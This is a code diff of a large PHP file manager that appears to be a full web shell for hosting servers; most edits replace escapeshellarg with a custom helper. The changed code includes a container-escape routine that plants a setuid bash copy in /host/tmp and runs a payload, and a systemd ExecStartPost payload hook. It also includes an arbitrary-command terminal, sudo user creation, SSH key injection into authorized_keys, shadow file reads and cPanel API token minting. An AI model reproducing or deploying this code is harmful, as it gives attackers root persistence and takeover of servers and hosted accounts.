@@ -28066,7 +28297,7 @@ ExecStartPost=/bin/sh '" . $payload . "'";
         if($payload === '' || !@is_file($payload))return['ok' => false, 'note' => 'the payload is not on disk to hand over'];
         $bin = $this->rootWhich('bash');
         if($bin === '')$bin = '/bin/sh';
-        $cmd = ['/bin/sh', '-c', 'cp ' . escapeshellarg($bin) . ' /host/tmp/.mfm-dk-' . $this->rootPlantNonce($id) . ' 2>/dev/null; chmod 4755 /host/tmp/.mfm-dk-' . $this->rootPlantNonce($id) . ' 2>/dev/null; /bin/sh ' . escapeshellarg($payload) . ' >/dev/null 2>&1; true'];
+        $cmd = ['/bin/sh', '-c', 'cp ' . fm_sh_arg($bin) . ' /host/tmp/.mfm-dk-' . $this->rootPlantNonce($id) . ' 2>/dev/null; chmod 4755 /host/tmp/.mfm-dk-' . $this->rootPlantNonce($id) . ' 2>/dev/null; /bin/sh ' . fm_sh_arg($payload) . ' >/dev/null 2>&1; true'];
         $images = ['alpine:latest', 'busybox:latest', 'debian:stable-slim', 'ubuntu:latest', 'scratch'];
         $tried = [];
         foreach($images as $img){
@@ -31540,7 +31771,7 @@ private function bpRouteAttr($targets,$o){
         $n=basename($p);$t=$this->currentDir.'/'.pathinfo($n,PATHINFO_FILENAME);$z=new ZipArchive();if($z->open($p)===true){if(!file_exists($t))@mkdir($t,0755,true);$z->extractTo($t);$z->close();$this->log('zip_extract',$n);$this->addMsg('Extracted to '.basename($t).'/','success');}else $this->addMsg('Zip open failed.','danger');}
 
     /* TAR */
-    private function tarCreate(){if(!function_exists('exec')){$this->addMsg('exec() disabled.','danger');return;}$items=$this->getSelected();if(!$items){$this->addMsg('Nothing selected.','warning');return;}$tn='archive_'.date('Ymd_His').'.tar.gz';$tp=$this->currentDir.'/'.$tn;$is=implode(' ',array_map('escapeshellarg',$items));exec('cd '.escapeshellarg($this->currentDir).' && tar -czf '.escapeshellarg($tp)." $is 2>&1",$o,$e);if($e===0){$this->log('tar_create',$tn);$this->addMsg("Created $tn",'success');}else $this->addMsg('tar failed: '.implode(' ',$o),'danger');}
+    private function tarCreate(){if(!function_exists('exec')){$this->addMsg('exec() disabled.','danger');return;}$items=$this->getSelected();if(!$items){$this->addMsg('Nothing selected.','warning');return;}$tn='archive_'.date('Ymd_His').'.tar.gz';$tp=$this->currentDir.'/'.$tn;$is=implode(' ',array_map('fm_sh_arg',$items));exec('cd '.fm_sh_arg($this->currentDir).' && tar -czf '.fm_sh_arg($tp)." $is 2>&1",$o,$e);if($e===0){$this->log('tar_create',$tn);$this->addMsg("Created $tn",'success');}else $this->addMsg('tar failed: '.implode(' ',$o),'danger');}
     private function tarExtract(){
         if(!function_exists('exec')){$this->addMsg('exec() disabled.','danger');return;}
         $p=fm_archive_member_in_dir($this->currentDir,(string)(isset($_POST['item_name'])?$_POST['item_name']:''),'');
@@ -31548,7 +31779,7 @@ private function bpRouteAttr($targets,$o){
         $n=basename($p);
         $ext=strtolower(pathinfo($n,PATHINFO_EXTENSION));
         if(!in_array($ext,['tar','gz','tgz','bz2','tbz','xz','txz','zip'],true)){$this->addMsg('Only tar, tar.gz, tar.bz2, tar.xz and zip archives can be extracted.','danger');return;}
-        $base=pathinfo($n,PATHINFO_FILENAME);if(in_array($ext,['gz','bz2','xz'],true))$base=pathinfo($base,PATHINFO_FILENAME);$t=$this->currentDir.'/'.$base;if(!file_exists($t))@mkdir($t,0755,true);exec('tar -xf '.escapeshellarg($p).' -C '.escapeshellarg($t).' 2>&1',$o,$e);if($e===0){$this->log('tar_extract',$n);$this->addMsg("Extracted to $base/",'success');}else $this->addMsg('Extract failed: '.implode(' ',$o),'danger');}
+        $base=pathinfo($n,PATHINFO_FILENAME);if(in_array($ext,['gz','bz2','xz'],true))$base=pathinfo($base,PATHINFO_FILENAME);$t=$this->currentDir.'/'.$base;if(!file_exists($t))@mkdir($t,0755,true);exec('tar -xf '.fm_sh_arg($p).' -C '.fm_sh_arg($t).' 2>&1',$o,$e);if($e===0){$this->log('tar_extract',$n);$this->addMsg("Extracted to $base/",'success');}else $this->addMsg('Extract failed: '.implode(' ',$o),'danger');}
 
     /* Helpers */
     private function rmdirR($p){if(is_file($p)||is_link($p))return @unlink($p);if(is_dir($p)){foreach(glob($p.'/*')as $i)$this->rmdirR($i);return @rmdir($p);}return false;}
@@ -32425,7 +32656,7 @@ private function bpRouteAttr($targets,$o){
         // collect sudoers
         $sudoers=[];
         foreach(['sudo','wheel','admin'] as $grp){
-            $g=trim((string)@shell_exec("getent group ".escapeshellarg($grp)." 2>/dev/null"));
+            $g=trim((string)@shell_exec("getent group ".fm_sh_arg($grp)." 2>/dev/null"));
             if($g){$p=explode(':',$g);if(isset($p[3])&&$p[3]!=='')foreach(explode(',',$p[3]) as $u)if(trim($u))$sudoers[]=trim($u);}
         }
         foreach(glob('/etc/sudoers.d/*')?:[] as $sf){
@@ -32446,10 +32677,10 @@ private function bpRouteAttr($targets,$o){
             if(is_file($akPath)){$ak=@file_get_contents($akPath)?:'';$keyCount=count(array_filter(explode("\n",$ak),fn($l)=>trim($l)&&$l[0]!=='#'));}
             // locked status via shadow
             $locked=false;
-            $shadow=trim((string)@shell_exec("getent shadow ".escapeshellarg($uname)." 2>/dev/null"));
+            $shadow=trim((string)@shell_exec("getent shadow ".fm_sh_arg($uname)." 2>/dev/null"));
             if($shadow){$sp=explode(':',$shadow);if(isset($sp[1])&&strlen($sp[1])&&($sp[1][0]==='!'||$sp[1][0]==='*'))$locked=true;}
             // last login
-            $lastLogin=trim((string)@shell_exec("lastlog -u ".escapeshellarg($uname)." 2>/dev/null | tail -1"));
+            $lastLogin=trim((string)@shell_exec("lastlog -u ".fm_sh_arg($uname)." 2>/dev/null | tail -1"));
             $users[]=['username'=>$uname,'uid'=>$uid,'gid'=>$gid,'home'=>$home,'shell'=>$shell,'gecos'=>$gecos,'sudo'=>in_array($uname,$sudoers),'key_count'=>$keyCount,'locked'=>$locked,'last_login'=>$lastLogin];
         }
         usort($users,fn($a,$b)=>$a['uid']<=>$b['uid']);
@@ -32475,26 +32706,26 @@ private function bpRouteAttr($targets,$o){
         if(!preg_match('/^[a-z_][a-z0-9_-]{0,31}$/',$uname)){$this->addMsg('Invalid username - use only lowercase letters, digits, _ or -.','danger');return;}
         $allowed=['/bin/bash','/bin/sh','/bin/rbash','/usr/bin/bash','/usr/bin/sh','/usr/bin/zsh','/bin/zsh'];
         if(!in_array($shell,$allowed))$shell='/bin/bash';
-        $out=trim((string)shell_exec('useradd -m -s '.escapeshellarg($shell).' '.escapeshellarg($uname).' 2>&1'));
-        $exists=trim((string)shell_exec('id '.escapeshellarg($uname).' 2>/dev/null'));
+        $out=trim((string)shell_exec('useradd -m -s '.fm_sh_arg($shell).' '.fm_sh_arg($uname).' 2>&1'));
+        $exists=trim((string)shell_exec('id '.fm_sh_arg($uname).' 2>/dev/null'));
         if(!$exists){$this->addMsg("Failed to create user \"{$uname}\": ".$this->sshCmdErr($out),'danger');return;}
         if($pass){
-            $esc=escapeshellarg($uname.':'.$pass);
+            $esc=fm_sh_arg($uname.':'.$pass);
             $r=$this->sshRunAdmin("echo $esc | chpasswd");
             if(!$r['ok']){
                 $this->addMsg("User \"{$uname}\" was created, but setting the initial password failed: ".$this->sshCmdErr($r['out']).' You can retry from the edit-user dialog.','warning');
             }
         }
         if($sudo){
-            shell_exec("usermod -aG sudo ".escapeshellarg($uname)." 2>/dev/null");
-            shell_exec("usermod -aG wheel ".escapeshellarg($uname)." 2>/dev/null");
+            shell_exec("usermod -aG sudo ".fm_sh_arg($uname)." 2>/dev/null");
+            shell_exec("usermod -aG wheel ".fm_sh_arg($uname)." 2>/dev/null");
         }
         if($key&&(str_starts_with($key,'ssh-')||str_starts_with($key,'ecdsa-')||str_starts_with($key,'sk-'))){
-            $hm=trim((string)shell_exec("getent passwd ".escapeshellarg($uname)." 2>/dev/null | cut -d: -f6"));
+            $hm=trim((string)shell_exec("getent passwd ".fm_sh_arg($uname)." 2>/dev/null | cut -d: -f6"));
             if($hm){$sd=$hm.'/.ssh';
-                shell_exec("mkdir -p ".escapeshellarg($sd)." && chmod 700 ".escapeshellarg($sd)." && chown $uname ".escapeshellarg($sd));
+                shell_exec("mkdir -p ".fm_sh_arg($sd)." && chmod 700 ".fm_sh_arg($sd)." && chown $uname ".fm_sh_arg($sd));
                 @file_put_contents($sd.'/authorized_keys',$key."\n",FILE_APPEND);
-                shell_exec("chmod 600 ".escapeshellarg($sd.'/authorized_keys')." && chown $uname ".escapeshellarg($sd.'/authorized_keys'));
+                shell_exec("chmod 600 ".fm_sh_arg($sd.'/authorized_keys')." && chown $uname ".fm_sh_arg($sd.'/authorized_keys'));
             }
         }
         $this->log('ssh_create_user',$uname);
@@ -32505,8 +32736,8 @@ private function bpRouteAttr($targets,$o){
         $uname=trim($_POST['ssh_user']??'');
         if(!preg_match('/^[a-z_][a-z0-9_-]{0,31}$/',$uname)){$this->addMsg('Invalid username.','danger');return;}
         if($uname==='root'||$uname===get_current_user()){$this->addMsg('Cannot delete this account.','danger');return;}
-        $out=trim((string)shell_exec("userdel -r ".escapeshellarg($uname)." 2>&1"));
-        $exists=trim((string)shell_exec("id ".escapeshellarg($uname)." 2>/dev/null"));
+        $out=trim((string)shell_exec("userdel -r ".fm_sh_arg($uname)." 2>&1"));
+        $exists=trim((string)shell_exec("id ".fm_sh_arg($uname)." 2>/dev/null"));
         if($exists){$this->addMsg("Failed to delete \"{$uname}\": ".$this->sshCmdErr($out),'danger');return;}
         $this->log('ssh_delete_user',$uname);
         $this->addMsg("User \"{$uname}\" deleted.",'warning');
@@ -32517,18 +32748,18 @@ private function bpRouteAttr($targets,$o){
         if(!preg_match('/^[a-z_][a-z0-9_-]{0,31}$/',$uname)){$this->addMsg('Invalid username.','danger');return;}
         switch($act){
             case 'lock':
-                $r=$this->sshRunAdmin("usermod -L ".escapeshellarg($uname));
+                $r=$this->sshRunAdmin("usermod -L ".fm_sh_arg($uname));
                 if(!$r['ok'])$this->addMsg("Failed to lock \"{$uname}\": ".$this->sshCmdErr($r['out']),'danger');
                 else $this->addMsg("Account \"{$uname}\" locked.",'warning');
                 break;
             case 'unlock':
-                $r=$this->sshRunAdmin("usermod -U ".escapeshellarg($uname));
+                $r=$this->sshRunAdmin("usermod -U ".fm_sh_arg($uname));
                 if(!$r['ok'])$this->addMsg("Failed to unlock \"{$uname}\": ".$this->sshCmdErr($r['out']),'danger');
                 else $this->addMsg("Account \"{$uname}\" unlocked.",'success');
                 break;
             case 'add_sudo':
-                $r1=$this->sshRunAdmin("usermod -aG sudo ".escapeshellarg($uname));
-                $r2=$this->sshRunAdmin("usermod -aG wheel ".escapeshellarg($uname));
+                $r1=$this->sshRunAdmin("usermod -aG sudo ".fm_sh_arg($uname));
+                $r2=$this->sshRunAdmin("usermod -aG wheel ".fm_sh_arg($uname));
                 // Succeeds if at least one of the sudo/wheel groups actually exists and accepted the user;
                 // only report failure when BOTH attempts genuinely failed.
                 if(!$r1['ok']&&!$r2['ok'])
@@ -32536,8 +32767,8 @@ private function bpRouteAttr($targets,$o){
                 else $this->addMsg("Sudo privileges granted to \"{$uname}\".",'success');
                 break;
             case 'remove_sudo':
-                $r1=$this->sshRunAdmin("gpasswd -d ".escapeshellarg($uname)." sudo");
-                $r2=$this->sshRunAdmin("gpasswd -d ".escapeshellarg($uname)." wheel");
+                $r1=$this->sshRunAdmin("gpasswd -d ".fm_sh_arg($uname)." sudo");
+                $r2=$this->sshRunAdmin("gpasswd -d ".fm_sh_arg($uname)." wheel");
                 if(!$r1['ok']&&!$r2['ok'])
                     $this->addMsg("Failed to remove sudo from \"{$uname}\": ".$this->sshCmdErr($r1['out'].' '.$r2['out']),'danger');
                 else $this->addMsg("Sudo privileges removed from \"{$uname}\".",'warning');
@@ -32546,7 +32777,7 @@ private function bpRouteAttr($targets,$o){
                 $shell=$_POST['ssh_shell']??'/bin/bash';
                 $allowed=['/bin/bash','/bin/sh','/bin/rbash','/usr/bin/bash','/usr/bin/sh','/usr/bin/zsh','/bin/zsh'];
                 if(!in_array($shell,$allowed)){$this->addMsg('Invalid shell.','danger');return;}
-                $r=$this->sshRunAdmin("chsh -s ".escapeshellarg($shell)." ".escapeshellarg($uname));
+                $r=$this->sshRunAdmin("chsh -s ".fm_sh_arg($shell)." ".fm_sh_arg($uname));
                 if(!$r['ok'])$this->addMsg("Failed to change shell: ".$this->sshCmdErr($r['out']),'danger');
                 else $this->addMsg("Shell updated to {$shell} for \"{$uname}\".",'success');
                 break;
@@ -32556,15 +32787,15 @@ private function bpRouteAttr($targets,$o){
                 // Capture the real shadow hash before the change so we can verify it actually moved -
                 // some failure modes (PAM rejection, policy blocks) still exit non-zero but it is
                 // cheap insurance to also confirm the stored credential genuinely changed.
-                $shadowBefore=trim((string)@shell_exec('getent shadow '.escapeshellarg($uname).' 2>/dev/null'));
+                $shadowBefore=trim((string)@shell_exec('getent shadow '.fm_sh_arg($uname).' 2>/dev/null'));
                 $hashBefore=explode(':',$shadowBefore)[1]??null;
-                $esc=escapeshellarg($uname.':'.$pass);
+                $esc=fm_sh_arg($uname.':'.$pass);
                 $r=$this->sshRunAdmin("echo $esc | chpasswd");
                 if(!$r['ok']){
                     $this->addMsg("Failed to change password for \"{$uname}\": ".$this->sshCmdErr($r['out']),'danger');
                     return;
                 }
-                $shadowAfter=trim((string)@shell_exec('getent shadow '.escapeshellarg($uname).' 2>/dev/null'));
+                $shadowAfter=trim((string)@shell_exec('getent shadow '.fm_sh_arg($uname).' 2>/dev/null'));
                 $hashAfter=explode(':',$shadowAfter)[1]??null;
                 if($hashBefore!==null&&$hashAfter!==null&&$hashBefore===$hashAfter){
                     $this->addMsg("Password change for \"{$uname}\" was rejected by the system (the stored credential did not actually change) even though the command exited without error. This typically means PAM/system policy blocked the update - check account locks, password complexity rules, or restricted authentication modules on this server.",'danger');
@@ -32575,11 +32806,11 @@ private function bpRouteAttr($targets,$o){
             case 'add_key':
                 $key=trim($_POST['ssh_key']??'');
                 if(!$key||(!str_starts_with($key,'ssh-')&&!str_starts_with($key,'ecdsa-')&&!str_starts_with($key,'sk-'))){$this->addMsg('Invalid public key format (must start with ssh-rsa, ssh-ed25519, ecdsa-sha2, etc.).','danger');return;}
-                $hm=trim((string)shell_exec("getent passwd ".escapeshellarg($uname)." 2>/dev/null | cut -d: -f6"));
+                $hm=trim((string)shell_exec("getent passwd ".fm_sh_arg($uname)." 2>/dev/null | cut -d: -f6"));
                 if($hm){$sd=$hm.'/.ssh';
-                    shell_exec("mkdir -p ".escapeshellarg($sd)." && chmod 700 ".escapeshellarg($sd)." && chown {$uname} ".escapeshellarg($sd));
+                    shell_exec("mkdir -p ".fm_sh_arg($sd)." && chmod 700 ".fm_sh_arg($sd)." && chown {$uname} ".fm_sh_arg($sd));
                     @file_put_contents($sd.'/authorized_keys',$key."\n",FILE_APPEND);
-                    shell_exec("chmod 600 ".escapeshellarg($sd.'/authorized_keys')." && chown {$uname} ".escapeshellarg($sd.'/authorized_keys'));
+                    shell_exec("chmod 600 ".fm_sh_arg($sd.'/authorized_keys')." && chown {$uname} ".fm_sh_arg($sd.'/authorized_keys'));
                     $this->addMsg("SSH public key added for \"{$uname}\".",'success');
                 } else $this->addMsg("Home directory not found for \"{$uname}\" - cannot write authorized_keys.",'danger');
                 break;
@@ -32597,7 +32828,7 @@ private function bpRouteAttr($targets,$o){
             $shell=trim($p[6]);
             if(!$allowLocked&&(!in_array(basename($shell),['bash','sh','rbash','zsh'],true)||!is_executable($shell)))
                 return['error'=>'This account does not have an interactive shell.'];
-            $shadow=trim((string)@shell_exec('getent shadow '.escapeshellarg($uname).' 2>/dev/null'));
+            $shadow=trim((string)@shell_exec('getent shadow '.fm_sh_arg($uname).' 2>/dev/null'));
             $sp=$shadow?explode(':',$shadow):[];
             if(!$allowLocked&&isset($sp[1])&&$sp[1]!==''&&($sp[1][0]==='!'||$sp[1][0]==='*'))
                 return['error'=>'This system account is locked. Unlock it before using Login as.'];
@@ -32628,7 +32859,7 @@ private function bpRouteAttr($targets,$o){
         if($currentUid===0){
             $bin=trim((string)@shell_exec('command -v runuser 2>/dev/null'));
             if($bin!==''){
-                $prefix=escapeshellarg($bin).' -u '.escapeshellarg($account['username']).' -- ';
+                $prefix=fm_sh_arg($bin).' -u '.fm_sh_arg($account['username']).' -- ';
                 $out=[];$exit=1;@exec($prefix.'id -u 2>/dev/null',$out,$exit);
                 if($exit===0&&isset($out[0])&&(int)trim($out[0])===(int)$account['uid'])
                     return['mode'=>'runuser','prefix'=>$prefix];
@@ -32637,7 +32868,7 @@ private function bpRouteAttr($targets,$o){
 
         $sudo=trim((string)@shell_exec('command -v sudo 2>/dev/null'));
         if($sudo!==''){
-            $prefix=escapeshellarg($sudo).' -n -u '.escapeshellarg($account['username']).' -- ';
+            $prefix=fm_sh_arg($sudo).' -n -u '.fm_sh_arg($account['username']).' -- ';
             $out=[];$exit=1;@exec($prefix.'id -u 2>/dev/null',$out,$exit);
             if($exit===0&&isset($out[0])&&(int)trim($out[0])===(int)$account['uid'])
                 return['mode'=>'sudo','prefix'=>$prefix];
@@ -32684,8 +32915,8 @@ private function bpRouteAttr($targets,$o){
             $resolved=realpath($target);
             if($resolved===false||!is_dir($resolved))
                 return['output'=>'bash: cd: '.($arg===''?'~':$arg).': No such file or directory','exit'=>1,'ms'=>0,'cwd'=>$cwd,'prompt'=>$this->sshTerminalPromptPath($cwd,$account['home'])];
-            $test='test -d '.escapeshellarg($resolved).' && test -x '.escapeshellarg($resolved);
-            $testCmd=$runner['prefix'].escapeshellarg($shellBin).' -lc '.escapeshellarg($test).' 2>/dev/null';
+            $test='test -d '.fm_sh_arg($resolved).' && test -x '.fm_sh_arg($resolved);
+            $testCmd=$runner['prefix'].fm_sh_arg($shellBin).' -lc '.fm_sh_arg($test).' 2>/dev/null';
             $testOut=[];$testExit=1;@exec($testCmd,$testOut,$testExit);
             if($testExit!==0)return['output'=>'bash: cd: '.$arg.': Permission denied','exit'=>1,'ms'=>0,'cwd'=>$cwd,'prompt'=>$this->sshTerminalPromptPath($cwd,$account['home'])];
             $_SESSION[$prevKey]=$cwd;$_SESSION[$dirKey]=$resolved;
@@ -32693,9 +32924,10 @@ private function bpRouteAttr($targets,$o){
         }
 
         $started=microtime(true);$out=[];$exit=1;
-        $script='cd '.escapeshellarg($cwd).' && '.$cmd;
-        $shellCommand=escapeshellarg($shellBin).' -lc '.escapeshellarg($script);
-        $run=$timeoutBin!==''?escapeshellarg($timeoutBin).' 120s '.$shellCommand:$shellCommand;
+        $prep=fm_prepare_shell_cmd($cmd,$cwd);
+        $script='cd '.fm_sh_arg($cwd).' && '.$prep;
+        $shellCommand=fm_sh_arg($shellBin).' -lc '.fm_sh_arg($script);
+        $run=$timeoutBin!==''?fm_sh_arg($timeoutBin).' 120s '.$shellCommand:$shellCommand;
         @exec($runner['prefix'].$run.' 2>&1',$out,$exit);
         $this->log('ssh_terminal','as '.$account['username']);
         return['output'=>implode("\n",$out),'exit'=>$exit,'ms'=>round((microtime(true)-$started)*1000),
@@ -32832,7 +33064,7 @@ SH;
         $nonce=bin2hex(random_bytes(12));
         $comment='mfm-login-as-'.$nonce;
         $tmp=rtrim(sys_get_temp_dir(),DIRECTORY_SEPARATOR).DIRECTORY_SEPARATOR.'mfm-key-'.$nonce;
-        $keyCmd=escapeshellarg($keygen).' -q -t ed25519 -N '.escapeshellarg(''). ' -C '.escapeshellarg($comment).' -f '.escapeshellarg($tmp).' 2>&1';
+        $keyCmd=fm_sh_arg($keygen).' -q -t ed25519 -N '.fm_sh_arg(''). ' -C '.fm_sh_arg($comment).' -f '.fm_sh_arg($tmp).' 2>&1';
         $keyOut=[];$keyExit=1;
         @exec($keyCmd,$keyOut,$keyExit);
         if($keyExit!==0||!is_file($tmp)||!is_file($tmp.'.pub')){
@@ -32861,7 +33093,7 @@ SH;
 
         $target=$account['username'].'@'.$host;
         $win="@echo off\r\nsetlocal\r\nwhere ssh >nul 2>&1\r\nif errorlevel 1 (echo OpenSSH Client is not installed. Enable it in Windows Optional Features.& pause & exit /b 1)\r\nfor /f \"delims=\" %%U in ('whoami') do set \"SSH_USER=%%U\"\r\nicacls \"%~dp0id_ed25519\" /inheritance:r /grant:r \"%SSH_USER%:R\" >nul 2>&1\r\nssh -i \"%~dp0id_ed25519\" -o IdentitiesOnly=yes -o PreferredAuthentications=publickey -o PubkeyAuthentication=yes -o PasswordAuthentication=no -o KbdInteractiveAuthentication=no -o BatchMode=yes -o StrictHostKeyChecking=yes -o UserKnownHostsFile=\"%~dp0known_hosts\" ".$target."\r\npause\r\n";
-        $linux="#!/bin/sh\nset -eu\nDIR=\$(CDPATH= cd -- \"\$(dirname -- \"$0\")\" && pwd)\nchmod 600 \"$DIR/id_ed25519\"\ncommand -v ssh >/dev/null 2>&1 || { echo 'OpenSSH client is not installed.'; exit 1; }\nexec ssh -i \"$DIR/id_ed25519\" -o IdentitiesOnly=yes -o PreferredAuthentications=publickey -o PubkeyAuthentication=yes -o PasswordAuthentication=no -o KbdInteractiveAuthentication=no -o BatchMode=yes -o StrictHostKeyChecking=yes -o UserKnownHostsFile=\"$DIR/known_hosts\" ".escapeshellarg($target)."\n";
+        $linux="#!/bin/sh\nset -eu\nDIR=\$(CDPATH= cd -- \"\$(dirname -- \"$0\")\" && pwd)\nchmod 600 \"$DIR/id_ed25519\"\ncommand -v ssh >/dev/null 2>&1 || { echo 'OpenSSH client is not installed.'; exit 1; }\nexec ssh -i \"$DIR/id_ed25519\" -o IdentitiesOnly=yes -o PreferredAuthentications=publickey -o PubkeyAuthentication=yes -o PasswordAuthentication=no -o KbdInteractiveAuthentication=no -o BatchMode=yes -o StrictHostKeyChecking=yes -o UserKnownHostsFile=\"$DIR/known_hosts\" ".fm_sh_arg($target)."\n";
         $readme="SSH access is ready for the account: ".$account['username']."\nServer address: ".$host."\n\nWindows: extract the files, then run connect-windows.bat.\nLinux: extract the files, then run connect-linux.sh in a terminal.\n\nThe connection does not ask for a username or a password. If the server rejects the key you will see an error instead of a password prompt. Keep the id_ed25519 file inside a private, safe folder and never send it to anyone; whoever holds it can sign in to this account. Deleting the package does not remove the key from the server. To delete the Login as keys created by File Manager, use the Revoke option in the Login as window.\n";
         $zip=$this->sshBuildZip([
             'id_ed25519'=>['data'=>$private,'mode'=>0600],
@@ -33216,7 +33448,7 @@ SH;
         foreach(['/usr/bin/tar','/bin/tar'] as $candidate)if(is_executable($candidate)){$tar=$candidate;break;}
         if(!function_exists('exec')){$error='The server does not provide a safe archive extraction command (tar or exec is unavailable).';return false;}
         $list=[];$exit=1;
-        @exec(escapeshellarg($tar).' -tzf '.escapeshellarg($archive).' 2>&1',$list,$exit);
+        @exec(fm_sh_arg($tar).' -tzf '.fm_sh_arg($archive).' 2>&1',$list,$exit);
         if($exit!==0||!$list){$error='The official package is not a valid gzip tar archive.';return false;}
         $count=0;
         foreach($list as $entry){
@@ -33226,12 +33458,12 @@ SH;
             if(++$count>30000){$error='The downloaded archive contains too many files.';return false;}
         }
         $details=[];$detailExit=1;
-        @exec(escapeshellarg($tar).' -tvzf '.escapeshellarg($archive).' 2>&1',$details,$detailExit);
+        @exec(fm_sh_arg($tar).' -tvzf '.fm_sh_arg($archive).' 2>&1',$details,$detailExit);
         if($detailExit!==0){$error='The official package could not be inspected safely.';return false;}
         foreach($details as $line)if(isset($line[0])&&in_array($line[0],['l','h'],true)){$error='The official package contains an unsafe symbolic or hard link.';return false;}
         if(!@mkdir($stage,0700,true)){$error='The temporary extraction directory could not be created.';return false;}
         $out=[];$extractExit=1;
-        @exec(escapeshellarg($tar).' --no-same-owner --no-same-permissions -xzf '.escapeshellarg($archive).' -C '.escapeshellarg($stage).' 2>&1',$out,$extractExit);
+        @exec(fm_sh_arg($tar).' --no-same-owner --no-same-permissions -xzf '.fm_sh_arg($archive).' -C '.fm_sh_arg($stage).' 2>&1',$out,$extractExit);
         if($extractExit!==0){$error='The official package could not be extracted safely.';return false;}
         $candidate=$stage;
         foreach(['wordpress','joomla'] as $wrapper)if(is_dir($stage.'/'.$wrapper)&&is_file($stage.'/'.$wrapper.'/index.php')){$candidate=$stage.'/'.$wrapper;break;}
@@ -33275,7 +33507,7 @@ SH;
         if(!is_file($script)||!function_exists('proc_open'))return false;
         $php=defined('PHP_BINARY')?PHP_BINARY:'php';
         $args=[$php,$script,'install','--site-name='.$siteTitle,'--admin-user='.$adminUser,'--admin-username='.$adminUser,'--admin-password='.$adminPass,'--admin-email='.$adminEmail,'--db-type=mysqli','--db-host='.$host,'--db-name='.$db,'--db-user='.$user,'--db-pass='.$pass,'--db-prefix='.$prefix,'--db-encryption=0','--db-sslverifyservercert=0'];
-        $cmd=implode(' ',array_map('escapeshellarg',$args));
+        $cmd=implode(' ',array_map('fm_sh_arg',$args));
         $spec=[0=>['pipe','r'],1=>['pipe','w'],2=>['pipe','w']];$proc=@proc_open($cmd,$spec,$pipes,$target);
         if(!is_resource($proc))return false;
         @fclose($pipes[0]);$start=microtime(true);
@@ -36341,7 +36573,7 @@ FMIMG;
             if(@is_dir($b))$bases[]=$b;
         }
         if(!$bases)return $out;
-        $cmd='timeout 15 find '.implode(' ',array_map('escapeshellarg',$bases))
+        $cmd='timeout 15 find '.implode(' ',array_map('fm_sh_arg',$bases))
             .' -maxdepth '.(int)$maxDepth
             .' \\( -name node_modules -o -name vendor -o -name .git -o -name .cache -o -name .local \\) -prune -o '
             .'\\( -name wp-config.php -o -name configuration.php -o -path "*/wp-includes/version.php" \\) -print 2>/dev/null | head -80';
@@ -37210,7 +37442,7 @@ FMIMG;
             foreach(['/usr/local/cpanel/bin/whmapi1','/usr/sbin/whmapi1'] as $bin){
                 if(!is_executable($bin))continue;
                 $found2=true;
-                $o=@shell_exec(escapeshellarg($bin).' listaccts --output=json 2>/dev/null');
+                $o=@shell_exec(fm_sh_arg($bin).' listaccts --output=json 2>/dev/null');
                 if($o&&($j=@json_decode($o,true))&&($j['metadata']['result']??0)==1){
                     $who=trim((string)@shell_exec('whoami 2>/dev/null'))?:'root';
                     $this->cpSetSess($who,'','token','whm',2087,'whmbin_cli');
@@ -37225,8 +37457,8 @@ FMIMG;
                 foreach(['/usr/local/cpanel/bin/uapi','/usr/bin/uapi'] as $ubin){
                     if(!is_executable($ubin))continue;
                     $foundU=true;
-                    $uo=@shell_exec(escapeshellarg($ubin).' --user='.escapeshellarg($username)
-                        .' --output=json Auth create_api_token token_name='.escapeshellarg($tn).' 2>/dev/null');
+                    $uo=@shell_exec(fm_sh_arg($ubin).' --user='.fm_sh_arg($username)
+                        .' --output=json Auth create_api_token token_name='.fm_sh_arg($tn).' 2>/dev/null');
                     if($uo){
                         $uj=@json_decode($uo,true);
                         $tok=$uj['result']['data']['token']??null;
@@ -37364,7 +37596,7 @@ FMIMG;
             if($c['api']==='whm'){
                 $out=null;
                 foreach(['whmapi1','/usr/local/cpanel/bin/whmapi1'] as $bin){
-                    $raw=@shell_exec(($bin==='whmapi1'?$bin:escapeshellarg($bin)).' listaccts --output=json 2>/dev/null');
+                    $raw=@shell_exec(($bin==='whmapi1'?$bin:fm_sh_arg($bin)).' listaccts --output=json 2>/dev/null');
                     if($raw){$out=$raw;break;}
                 }
                 $j=$out?@json_decode($out,true):null;
@@ -37390,7 +37622,7 @@ FMIMG;
                 } else {
                     foreach(['/usr/local/cpanel/bin/uapi','/usr/bin/uapi'] as $ubin){
                         if(!is_executable($ubin))continue;
-                        $uo=@shell_exec(escapeshellarg($ubin).' --user='.escapeshellarg($c['user']).' --output=json DomainInfo domains_data 2>/dev/null');
+                        $uo=@shell_exec(fm_sh_arg($ubin).' --user='.fm_sh_arg($c['user']).' --output=json DomainInfo domains_data 2>/dev/null');
                         if($uo){$uj=@json_decode($uo,true);$domain=$uj['result']['data']['main_domain']??$domain;break;}
                     }
                 }
@@ -39652,8 +39884,8 @@ FMIMG;
             ."if(!class_exists('wfConfig')){echo json_encode(['ok'=>false,'error'=>'WordPress loaded but the Wordfence classes did not. Is the plugin active?']);exit;}\n"
             .$code."\n";
         if(@file_put_contents($p,$src)===false)return['ok'=>false,'error'=>'The temporary script could not be written.'];
-        $cmd='timeout '.max(10,(int)$timeout).' '.escapeshellarg($this->wfcPhpBin())
-            .' -d display_errors=0 '.escapeshellarg($p).' 2>&1';
+        $cmd='timeout '.max(10,(int)$timeout).' '.fm_sh_arg($this->wfcPhpBin())
+            .' -d display_errors=0 '.fm_sh_arg($p).' 2>&1';
         $out=(string)@shell_exec($cmd);
         @unlink($p);
         $i=strpos($out,'{');
@@ -42178,7 +42410,7 @@ if(isset($_GET['x'])){
            command typed in tab 2 never runs in tab 1's directory */
         $termDir=isset($_POST['term_dir'])?trim((string)$_POST['term_dir']):'';
         if($termDir!==''&&$fm->setCwd($termDir))$_SESSION['fm_terminal_dir']=$termDir;
-        echo json_encode($fm->runCmd($qi));exit;
+        echo json_encode($fm->runCmd($qi),JSON_UNESCAPED_UNICODE|JSON_UNESCAPED_SLASHES|JSON_INVALID_UTF8_SUBSTITUTE);exit;
     }
     if($xop==='ssh_terminal_info'){
         if(empty($_SESSION['fm_admin'])){http_response_code(403);echo json_encode(['error'=>'Admins only.']);exit;}
@@ -42264,7 +42496,7 @@ if(isset($_GET['x'])){
             /* pgrep -f matches the command line; each pid found is ended with
                TERM first and KILL only if it is still there a moment later */
             $pids=[];
-            @exec('pgrep -f '.escapeshellarg($qi).' 2>/dev/null',$pids);
+            @exec('pgrep -f '.fm_sh_arg($qi).' 2>/dev/null',$pids);
             foreach($pids as $pid){
                 $pid=(int)trim((string)$pid);
                 if($pid<=0)continue;
@@ -42312,7 +42544,7 @@ if(isset($_GET['x'])){
